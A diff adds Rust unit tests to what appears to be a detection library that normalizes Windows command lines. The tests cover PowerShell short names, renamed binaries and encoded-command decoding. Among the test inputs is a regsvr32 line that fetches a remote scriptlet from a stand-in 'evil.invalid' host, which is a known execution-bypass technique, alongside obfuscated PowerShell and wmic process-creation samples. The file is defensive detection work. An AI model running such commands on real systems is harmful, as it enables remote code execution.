@@ -334,3 +334,126 @@ fn utf8_base64_fallback_decodes_cleanly() {
         Some("Get-Process")
     );
 }
+
+#[test]
+fn powershell_83_short_names_and_original_filename_trigger_canonicalization_and_decode() {
+    use base64::Engine as _;
+    let payload = "Get-Process";
+    let utf16: Vec<u8> = payload.encode_utf16().flat_map(u16::to_le_bytes).collect();
+    let b64 = base64::engine::general_purpose::STANDARD.encode(utf16);
+
+    assert_eq!(
+        PowerShellEdition::from_image(r"C:\Windows\System32\WindowsPowerShell\v1.0\POWERS~1.EXE"),
+        Some(PowerShellEdition::WindowsPowerShell51)
+    );
+    assert_eq!(
+        PowerShellEdition::from_image("POWERS~2.EXE"),
+        Some(PowerShellEdition::WindowsPowerShell51)
+    );
+    assert_eq!(
+        PowerShellEdition::from_image("POWER~10.EXE"),
+        Some(PowerShellEdition::WindowsPowerShell51)
+    );
+    assert_eq!(
+        PowerShellEdition::from_image("PWSH~1.EXE"),
+        Some(PowerShellEdition::PowerShell7)
+    );
+    assert_eq!(
+        PowerShellEdition::from_image("pwsh.dll"),
+        Some(PowerShellEdition::PowerShell7)
+    );
+    assert_eq!(PowerShellEdition::from_image("powercfg.exe"), None);
+    assert_eq!(PowerShellEdition::from_image("POWERC~1.EXE"), None);
+    assert_eq!(PowerShellEdition::from_image("powers~abc.exe"), None);
+    assert_eq!(PowerShellEdition::from_image("pow~1.exe"), None);
+
+    // 8.3 short-name argv[0] triggers PowerShell canonicalization + Base64 decode.
+    let short_ps = normalize_cmdline(&format!("POWERS~1.EXE -v 2 -eNc {b64}"), None);
+    assert_eq!(
+        short_ps.powershell_edition,
+        Some(PowerShellEdition::WindowsPowerShell51)
+    );
+    assert!(short_ps.param_keys.iter().any(|k| k == "Version=2"));
+    assert!(short_ps.param_keys.iter().any(|k| k == "EncodedCommand"));
+    assert_eq!(short_ps.decoded_text.as_deref(), Some(payload));
+
+    let short_pwsh = normalize_cmdline(&format!("PWSH~1.EXE -enc {b64}"), None);
+    assert_eq!(
+        short_pwsh.powershell_edition,
+        Some(PowerShellEdition::PowerShell7)
+    );
+    assert!(short_pwsh.param_keys.iter().any(|k| k == "EncodedCommand"));
+    assert_eq!(short_pwsh.decoded_text.as_deref(), Some(payload));
+
+    // Renamed binary matched via OriginalFileName (including `pwsh.dll`).
+    let renamed = normalize_cmdline_with_original_filename(
+        &format!(r"C:\Temp\mytool.exe -v 2 -eNc {b64}"),
+        Some(r"C:\Temp\mytool.exe"),
+        Some("PowerShell.EXE"),
+    );
+    assert_eq!(
+        renamed.powershell_edition,
+        Some(PowerShellEdition::WindowsPowerShell51)
+    );
+    assert!(renamed.param_keys.iter().any(|k| k == "Version=2"));
+    assert!(renamed.param_keys.iter().any(|k| k == "EncodedCommand"));
+    assert_eq!(renamed.decoded_text.as_deref(), Some(payload));
+
+    let renamed_pwsh_dll =
+        normalize_cmdline(&format!(r"C:\Temp\mytool.exe -eNc {b64}"), Some("pwsh.dll"));
+    assert_eq!(
+        renamed_pwsh_dll.powershell_edition,
+        Some(PowerShellEdition::PowerShell7)
+    );
+    assert_eq!(renamed_pwsh_dll.decoded_text.as_deref(), Some(payload));
+
+    // Renamed image_hint does not mask a PowerShell argv[0].
+    let fallback_argv0 = normalize_cmdline(
+        &format!("powershell.exe -eNc {b64}"),
+        Some(r"C:\Temp\wrapper.exe"),
+    );
+    assert_eq!(
+        fallback_argv0.powershell_edition,
+        Some(PowerShellEdition::WindowsPowerShell51)
+    );
+    assert_eq!(fallback_argv0.decoded_text.as_deref(), Some(payload));
+}
+
+#[test]
+fn normalize_cmdline_strips_quotes_collapses_whitespace_and_keeps_switch_paths() {
+    let wmic = normalize_cmdline(
+        "wmic.exe   \"process\"\t\"call\"   \"create\" calc.exe",
+        None,
+    );
+    assert_eq!(wmic.normalized, "wmic.exe process call create calc.exe");
+
+    let regsvr = normalize_cmdline(
+        "regsvr32 /s /u \u{2013}i:\"http://evil.invalid/a.sct\" \"scrobj\".\"dll\"",
+        None,
+    );
+    assert_eq!(
+        regsvr.normalized,
+        "regsvr32 /s /u -i:http://evil.invalid/a.sct scrobj.dll"
+    );
+    assert!(
+        regsvr
+            .param_keys
+            .iter()
+            .any(|k| k == "i=http://evil.invalid/a.sct")
+    );
+
+    // Switch value containing `\` is kept, while POSIX paths like `/usr/bin/tool` are not switches.
+    let regsvr_local = normalize_cmdline(r"regsvr32 /i:C:\Temp\a.sct /usr/bin/tool", None);
+    assert!(
+        regsvr_local
+            .param_keys
+            .iter()
+            .any(|k| k == r"i=C:\Temp\a.sct")
+    );
+    assert!(
+        !regsvr_local
+            .param_keys
+            .iter()
+            .any(|k| k.contains("usr/bin"))
+    );
+}
